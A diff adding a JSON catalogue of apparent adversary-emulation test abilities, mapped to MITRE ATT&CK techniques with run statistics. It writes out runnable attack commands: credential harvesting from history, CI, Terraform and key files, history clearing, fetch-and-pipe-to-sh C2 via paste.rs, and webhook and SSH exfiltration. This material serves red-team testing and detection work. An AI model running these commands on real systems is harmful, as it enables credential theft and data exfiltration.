@@ -1,0 +1,5452 @@
+{
+ "attack": [
+  {
+   "ability_id": "de632c2d-a729-4b77-b781-6a6b09c148ba",
+   "name": "Find private keys",
+   "technique_id": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "command": "for i in .key .pgp .gpg .ppk .p12 .pem .pfx .cer .p7b .asc .crt;do find /etc -maxdepth 3 -name \"*${i}\" 2>/dev/null;done;",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "422526ec-27e9-429a-995b-c686a29561a4",
+   "name": "Dump history",
+   "technique_id": "T1552.003",
+   "technique_name": "Unsecured Credentials: Bash History",
+   "command": "cat ~/.bash_history",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "55f9600a-756f-496b-b27f-682052dc429c",
+   "name": "File Hunter Mission",
+   "technique_id": "T1565.001",
+   "technique_name": "Data Manipulation: Stored Data Manipulation",
+   "command": "./mission.go -duration 60 -extension .caldera -dir '/'",
+   "tactics": [
+    "impact"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "47d08617-5ce1-424a-8cc5-c9c978ce6bf9",
+   "name": "Leave note",
+   "technique_id": "T1491",
+   "technique_name": "Defacement",
+   "command": "echo \"proof that this machine was hacked.\" > message.txt",
+   "tactics": [
+    "impact"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 8,
+    "failed": 0,
+    "ran_invisible": 7
+   }
+  },
+  {
+   "ability_id": "6469befa-748a-4b9c-a96d-f191fde47d89",
+   "name": "Create staging directory",
+   "technique_id": "T1074.001",
+   "technique_name": "Data Staged: Local Data Staging",
+   "command": "mkdir -p staged && echo $PWD/staged",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 5,
+    "failed": 0,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "02de522f-7e0a-4544-8afc-0c195f400f5f",
+   "name": "Parse SSH config",
+   "technique_id": "T1005",
+   "technique_name": "Data from Local System",
+   "command": "pip install -q stormssh 2> /dev/null && storm list | sed 's/\\x1b\\[[0-9;]*m//g'",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "b007fe0c-c6b0-4fda-915c-255bbc070de2",
+   "name": "Copy Clipboard",
+   "technique_id": "T1115",
+   "technique_name": "Clipboard Data",
+   "command": "xclip -o",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "4cd4eb44-29a7-4259-91ae-e457b283a880",
+   "name": "Delete payload",
+   "technique_id": "T1070.004",
+   "technique_name": "Indicator Removal on Host: File Deletion",
+   "command": "",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "43b3754c-def4-4699-a673-1d85648fda6a",
+   "name": "Avoid logs",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal on Host: Clear Command History",
+   "command": "> $HOME/.bash_history && unset HISTFILE",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "36eecb80-ede3-442b-8774-956e906aff02",
+   "name": "1-min sleep",
+   "technique_id": "T1497.003",
+   "technique_name": "Virtualization/Sandbox Evasion: Time Based Evasion",
+   "command": "sleep 60",
+   "tactics": [
+    "discovery",
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "bd527b63-9f9e-46e0-9816-b8434d2b8989",
+   "name": "Current User",
+   "technique_id": "T1033",
+   "technique_name": "System Owner/User Discovery",
+   "command": "whoami",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "5a39d7ed-45c9-4a79-b581-e5fb99e24f65",
+   "name": "System processes",
+   "technique_id": "T1057",
+   "technique_name": "Process Discovery",
+   "command": "ps aux",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "c0da588f-79f0-4263-8998-7496b1a40596",
+   "name": "Identify active user",
+   "technique_id": "T1033",
+   "technique_name": "System Owner/User Discovery",
+   "command": "whoami",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "5f77ecf9-613f-4863-8d2f-ed6b447a4633",
+   "name": "Parse SSH known_hosts",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "cat ~/.ssh/known_hosts",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "e82f39e2-56f8-4f19-8376-b007f9ac5f8a",
+   "name": "Password Policy",
+   "technique_id": "T1201",
+   "technique_name": "Password Policy Discovery",
+   "command": "cat /etc/pam.d/common-password",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "b18e8767-b7ea-41a3-8e80-baf65a5ddef5",
+   "name": "Check Python",
+   "technique_id": "T1518",
+   "technique_name": "Software Discovery",
+   "command": "python3 --version;python2 --version;python --version",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "0093c0e0-68b6-4cab-b0d4-2b40b3c78f71",
+   "name": "enumerate VMs",
+   "technique_id": "T1057",
+   "technique_name": "Process Discovery",
+   "command": "acrnctl list",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "6c91884e-11ec-422f-a6ed-e76774b0daac",
+   "name": "View printer queue",
+   "technique_id": "T1120",
+   "technique_name": "Peripheral Device Discovery",
+   "command": "lpq -a",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "5c4dd985-89e3-4590-9b57-71fed66ff4e2",
+   "name": "Permission Groups Discovery",
+   "technique_id": "T1069.001",
+   "technique_name": "Permission Groups Discovery: Local Groups",
+   "command": "groups",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "fa6e8607-e0b1-425d-8924-9b894da5a002",
+   "name": "Get System Time",
+   "technique_id": "T1124",
+   "technique_name": "System Time Discovery",
+   "command": "date -u +\"%Y-%m-%dT%H:%M:%SZ\"",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "a0676fe1-cd52-482e-8dde-349b73f9aa69",
+   "name": "Preferred WIFI",
+   "technique_id": "T1016",
+   "technique_name": "System Network Configuration Discovery",
+   "command": "./wifi.sh pref",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "52177cc1-b9ab-4411-ac21-2eadc4b5d3b8",
+   "name": "List Directory",
+   "technique_id": "T1083",
+   "technique_name": "File and Directory Discovery",
+   "command": "ls",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "830bb6ed-9594-4817-b1a1-c298c0f9f425",
+   "name": "Check Chrome",
+   "technique_id": "T1518",
+   "technique_name": "Software Discovery",
+   "command": "which google-chrome",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "9849d956-37ea-49f2-a8b5-f2ca080b315d",
+   "name": "Check Go",
+   "technique_id": "T1518",
+   "technique_name": "Software Discovery",
+   "command": "which go",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "6e1a53c0-7352-4899-be35-fa7f364d5722",
+   "name": "Print Working Directory",
+   "technique_id": "T1083",
+   "technique_name": "File and Directory Discovery",
+   "command": "pwd",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "e8017c46-acb8-400c-a4b5-b3362b5b5baa",
+   "name": "Network Interface Configuration",
+   "technique_id": "T1016",
+   "technique_name": "System Network Configuration Discovery",
+   "command": "sudo ifconfig",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "638fb6bb-ba39-4285-93d1-7e4775b033a8",
+   "name": "Find System Network Connections",
+   "technique_id": "T1049",
+   "technique_name": "System Network Connections Discovery",
+   "command": "netstat -anto",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "335cea7b-bec0-48c6-adfb-6066070f5f68",
+   "name": "View Processes",
+   "technique_id": "T1057",
+   "technique_name": "Process Discovery",
+   "command": "ps",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "c1cd6388-3ced-48c7-a511-0434c6ba8f48",
+   "name": "Find local users",
+   "technique_id": "T1087.001",
+   "technique_name": "Account Discovery: Local Account",
+   "command": "cut -d: -f1 /etc/passwd | grep -v '_' | grep -v '#'",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "85341c8c-4ecb-4579-8f53-43e3e91d7617",
+   "name": "Collect ARP details",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "arp -a",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "bd6226bd86cbcd3e083f997194d66372",
+   "name": "Testing usage of uncommonly used port",
+   "technique_id": "T1571",
+   "technique_name": "Non-Standard Port",
+   "command": "echo quit | telnet google.com 8081; exit 0",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 6,
+    "failed": 0,
+    "ran_invisible": 6
+   }
+  },
+  {
+   "ability_id": "64f8b5ecc3a2d23125edd441ea5c8615",
+   "name": "scp remote file copy (pull)",
+   "technique_id": "T1105",
+   "technique_name": "Ingress Tool Transfer",
+   "command": "scp adversary@adversary-host:/tmp/adversary-scp /tmp/victim-files/",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "12334bd6582bf4fa6294c4c7ba22e310",
+   "name": "DGA Simulation (Python)",
+   "technique_id": "T1568.002",
+   "technique_name": "Dynamic Resolution: Domain Generation Algorithms",
+   "command": "python3 \"907120_T1568.002.py\"",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "409241b374eb623d42ce778ca2d28713",
+   "name": "rsync remote file copy (push)",
+   "technique_id": "T1105",
+   "technique_name": "Ingress Tool Transfer",
+   "command": "rsync -r /tmp/adversary-rsync/ victim@victim-host:/tmp/victim-files",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 14,
+    "ran_invisible": 14
+   }
+  },
+  {
+   "ability_id": "44c7b6d3c35fee09a71b5e23106a3f03",
+   "name": "sftp remote file copy (pull)",
+   "technique_id": "T1105",
+   "technique_name": "Ingress Tool Transfer",
+   "command": "sftp adversary@adversary-host:/tmp/adversary-sftp /tmp/victim-files/",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 8,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "810ebb2d039e78c1017dcb5efbd4a074",
+   "name": "Malicious User Agents - Nix",
+   "technique_id": "T1071.001",
+   "technique_name": "Application Layer Protocol: Web Protocols",
+   "command": "curl -s -A \"HttpBrowser/1.0\" -m3 www.google.com; curl -s -A \"Wget/1.9+cvs-stable (Red Hat modified)\" -m3 www.google.com; curl -s -A \"Opera/8.81 (Windows NT 6.0; U; en)\" -m3 www.google.com; curl -s -A \"*<|>*\" -m3 www.google.com",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "684de8827bcd48260b270d08c84f534c",
+   "name": "Bidirectional C2 Simulation via paste.rs (sh)",
+   "technique_id": "T1102.002",
+   "technique_name": "Web Service: Bidirectional Communication",
+   "command": "STAGE_URL=$(curl -s -X POST -d \"echo Simulated host discovery output\" \"https://paste.rs\"); echo \"Command staged at: $STAGE_URL\"; OUTPUT=$(curl -s \"$STAGE_URL\" | sh 2>&1); echo \"Fetched and executed command. Output: $OUTPUT\"; EXFIL_URL=$(echo \"$OUTPUT\" | curl -s -X POST --data-binary @- \"https://paste.rs\"); echo \"Results exfiltrated to: $EXFIL_URL\"; echo \"--- Attacker sees ---\"; curl -s \"$EXFIL_URL\"",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "d5c3d4d3a33600ba963db53932e355f7",
+   "name": "Base64 Encoded data.",
+   "technique_id": "T1132.001",
+   "technique_name": "Data Encoding: Standard Encoding",
+   "command": "echo -n 111-11-1111 | base64; curl -XPOST MTExLTExLTExMTE=.redcanary.com",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 12,
+    "ran_invisible": 12
+   }
+  },
+  {
+   "ability_id": "0cc48588b80e5e431f4e19117ed16553",
+   "name": "Execute Embedded Script in Image via Steganography",
+   "technique_id": "T1001.002",
+   "technique_name": "Data Obfuscation: Steganography",
+   "command": "cat \"PathToAtomicsFolder/script.sh\" | base64 | xxd -p | sed 's/../& /g' | xargs -n1 | xxd -r -p | cat \"PathToAtomicsFolder/image.jpg\" - > \"PathToAtomicsFolder/evil_image.jpg\"; strings \"PathToAtomicsFolder/evil_image.jpg\" | tail -n 1 | base64 -d | sh",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "647a0d65125862241590e68b2b682451",
+   "name": "Install and Run gost Tunnel Proxy",
+   "technique_id": "T1572",
+   "technique_name": "Protocol Tunneling",
+   "command": "nohup PathToAtomicsFolder/../ExternalPayloads/gost/gost -L socks5://:1080 >/dev/null 2>&1 &",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "806814854866002bd861b76b7a2ee2c9",
+   "name": "sftp remote file copy (push)",
+   "technique_id": "T1105",
+   "technique_name": "Ingress Tool Transfer",
+   "command": "sftp victim@victim-host:/tmp/victim-files/ <<< $'put /tmp/adversary-sftp'",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "253e8dc2d0195de95eae8e9ec7e350a9",
+   "name": "whois file download",
+   "technique_id": "T1105",
+   "technique_name": "Ingress Tool Transfer",
+   "command": "timeout --preserve-status 1 whois -h localhost -p 8443 \"Hello from Atomic Red Team test T1105\" > /tmp/T1105.whois.out",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "6cbeb1957c44509a939fa6828fce66b6",
+   "name": "scp remote file copy (push)",
+   "technique_id": "T1105",
+   "technique_name": "Ingress Tool Transfer",
+   "command": "scp /tmp/adversary-scp victim@victim-host:/tmp/victim-files/",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "ef9ac1316599e943e63ed5d446d89348",
+   "name": "rsync remote file copy (pull)",
+   "technique_id": "T1105",
+   "technique_name": "Ingress Tool Transfer",
+   "command": "rsync -r adversary@adversary-host:/tmp/adversary-rsync/ /tmp/victim-files",
+   "tactics": [
+    "command-and-control"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 15,
+    "ran_invisible": 14
+   }
+  },
+  {
+   "ability_id": "235df62bdf6b88453e41748ab928a5f3",
+   "name": "Simulate npm package installation on a Linux system",
+   "technique_id": "T1195.002",
+   "technique_name": "Supply Chain Compromise: Compromise Software Supply Chain",
+   "command": "kubectl run atomic-npm-install --image=node:18 --restart=Never --attach --rm -i -- bash -lc \"mkdir -p /tmp/test && cd /tmp/test && npm init -y >/dev/null 2>&1 && echo '--- package.json before install ---' && cat package.json && npm install tinycolor --no-audit --no-fund --no-package-lock && echo '--- package.json after install ---' && cat package.json\"",
+   "tactics": [
+    "initial-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "439e725ea58cfc27d764ae4cf56ef979",
+   "name": "Exfiltrate data as text over HTTPS using wget",
+   "technique_id": "T1048.002",
+   "technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Asymmetric Encrypted Non-C2 Protocol",
+   "command": "wget --post-data=\"msg=AtomicTestT1048.002\" --timeout=5 --no-check-certificate https://example.com/ --delete-after",
+   "tactics": [
+    "exfiltration"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "7db784562afbea0265fcafc4243b66de",
+   "name": "Exfiltration Over Alternative Protocol - SSH",
+   "technique_id": "T1048",
+   "technique_name": "Exfiltration Over Alternative Protocol",
+   "command": "tar czpf - /Users/* | openssl des3 -salt -pass atomic | ssh atomic@target.example.com 'cat > /Users.tar.gz.enc'",
+   "tactics": [
+    "exfiltration"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 6,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "bbb0df644aaeee17fa4c4ca0d3a8a29e",
+   "name": "Data Transfer Size Limits",
+   "technique_id": "T1030",
+   "technique_name": "Data Transfer Size Limits",
+   "command": "cd /tmp/T1030; split -b 5000000 T1030_urandom; ls -l /tmp/T1030",
+   "tactics": [
+    "exfiltration"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "5ac7f6ec1898d8d408f9cdc687262cc7",
+   "name": "Exfiltration Over Alternative Protocol - SSH",
+   "technique_id": "T1048",
+   "technique_name": "Exfiltration Over Alternative Protocol",
+   "command": "ssh target.example.com \"(cd /etc && tar -zcvf - *)\" > ./etc.tar.gz",
+   "tactics": [
+    "exfiltration"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "4ed84855217c70d4976ab502272f18e8",
+   "name": "Exfiltrate staged file to a Discord webhook with curl (bash)",
+   "technique_id": "T1567.004",
+   "technique_name": "Exfiltration Over Web Service: Exfiltration Over Webhook",
+   "command": "echo \"secrets, api keys, passwords - T1567.004 atomic test\" > \"/tmp/T1567.004_loot.txt\"; curl -s -F \"file=@/tmp/T1567.004_loot.txt\" \"https://discord.com/api/webhooks/000000000000000000/ReplaceWithYourWebhookToken\"",
+   "tactics": [
+    "exfiltration"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "8795d74ffed3f68575e1ddce59436eda",
+   "name": "Exfiltrate staged data to a Slack webhook with curl (sh)",
+   "technique_id": "T1567.004",
+   "technique_name": "Exfiltration Over Web Service: Exfiltration Over Webhook",
+   "command": "echo \"secrets, api keys, passwords - T1567.004 atomic test\" > \"/tmp/T1567.004_loot.txt\"; curl -s -X POST -H 'Content-type: application/json' --data \"{\\\"text\\\":\\\"$(cat /tmp/T1567.004_loot.txt)\\\"}\" \"https://hooks.slack.com/services/T00000000/B00000000/ReplaceWithYourWebhookToken\"",
+   "tactics": [
+    "exfiltration"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "65972141e42c62d41ec2827d05e5519d",
+   "name": "Python3 http.server",
+   "technique_id": "T1048.003",
+   "technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted Non-C2 Protocol",
+   "command": "[ \"$(uname)\" = 'FreeBSD' ] && alias python3=python3.9; if [ $(which python3) ]; then cd /tmp; python3 -m http.server 9090 & PID=$!; sleep 10; kill $PID; unset PID; fi",
+   "tactics": [
+    "exfiltration"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 58,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "001e7bd5a65a49faed2a68e1c541d7a9",
+   "name": "Exfiltrate data in a file over HTTPS using wget",
+   "technique_id": "T1048.002",
+   "technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Asymmetric Encrypted Non-C2 Protocol",
+   "command": "wget --post-file=\"3945c9_artifact\" --timeout=5 --no-check-certificate https://example.com/ --delete-after",
+   "tactics": [
+    "exfiltration"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 6,
+    "ran_invisible": 6
+   }
+  },
+  {
+   "ability_id": "bf6ef183d6113a0b7b5a9f69c8edb947",
+   "name": "Access Travis CI Config File",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -name '.travis.yml' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "fad0ac8a2741b1a2eb17a588bd616533",
+   "name": "Access Jenkinsfile",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -name 'Jenkinsfile' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "20fc1fff5b907b10fb174077c06e0632",
+   "name": "Search Through SQL History",
+   "technique_id": "T1552.003",
+   "technique_name": "Unsecured Credentials: Shell History",
+   "command": "cat ~/.mysql_history | grep -e 'pass' > /tmp/loot.txt",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "5bc9e7cff19ec744c001ad5bac07091c",
+   "name": "Find database credential files",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "for filename in .pgpass .my.cnf .mongorc.js; do;   find / -name \"$filename\" -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null; done",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "b519caebcd1a075d73fb656a47fc9179",
+   "name": "AWS - Retrieve EC2 Password Data using stratus",
+   "technique_id": "T1552",
+   "technique_name": "Unsecured Credentials",
+   "command": "export AWS_REGION=us-west-2 ; cd $PathToAtomicsFolder/T1552/src; echo \"starting warmup\"; ./stratus warmup aws.credential-access.ec2-get-password-data; echo \"starting detonate\"; ./stratus detonate aws.credential-access.ec2-get-password-data --force",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "13c2fcf67b344d42cd9dca8b9a310cdc",
+   "name": "Access /etc/passwd (Local)",
+   "technique_id": "T1003.008",
+   "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+   "command": "cat /etc/passwd > /tmp/T1003.008.txt; cat /tmp/T1003.008.txt",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "2ef6672fd5b1e94dab0f2af1c40a1d7c",
+   "name": "Access /etc/master.passwd (Local)",
+   "technique_id": "T1003.008",
+   "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+   "command": "sudo cat /etc/master.passwd > /tmp/T1003.008.txt; cat /tmp/T1003.008.txt",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "ef1e6cd5ce903eaf58e2d86b6a3a84e0",
+   "name": "Find Terraform credential files",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "for filename in terraform.tfvars terraform.tfstate; do find / -name \"$filename\" -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null; done",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "3f9c4a5334b24d3915b77b31d868ad57",
+   "name": "Find WireGuard configuration files",
+   "technique_id": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "command": "find /etc/wireguard -name '*.conf' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "ce80aa6103d54964024d6245530762c6",
+   "name": "Access Gitlab CI Config File",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -name '.gitlab-ci.yml' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "415773762400c08c68f4b0150c82a0ad",
+   "name": "Search Through Zsh History",
+   "technique_id": "T1552.003",
+   "technique_name": "Unsecured Credentials: Shell History",
+   "command": "cat ~/.zsh_history | grep -e '-p ' -e 'pass' -e 'ssh' > /tmp/loot.txt",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "fff79b345f1fcde60666974d3739670a",
+   "name": "Capture Passwords with MimiPenguin",
+   "technique_id": "T1003.007",
+   "technique_name": "OS Credential Dumping: Proc Filesystem",
+   "command": "sudo bash \"PathToAtomicsFolder/../ExternalPayloads/mimipenguin/mimipenguin.sh\" > \"/tmp/T1003.007Test3.txt\"; cat \"/tmp/T1003.007Test3.txt\"",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "927d62f0c59f2a0832d95562bc3e84e2",
+   "name": "LaZagne.py - Dump Credentials from Firefox Browser",
+   "technique_id": "T1555.003",
+   "technique_name": "Credentials from Password Stores: Credentials from Web Browsers",
+   "command": "python3 /tmp/LaZagne/Linux/laZagne.py browsers -firefox >> /tmp/firefox_password.txt",
+   "tactics": [
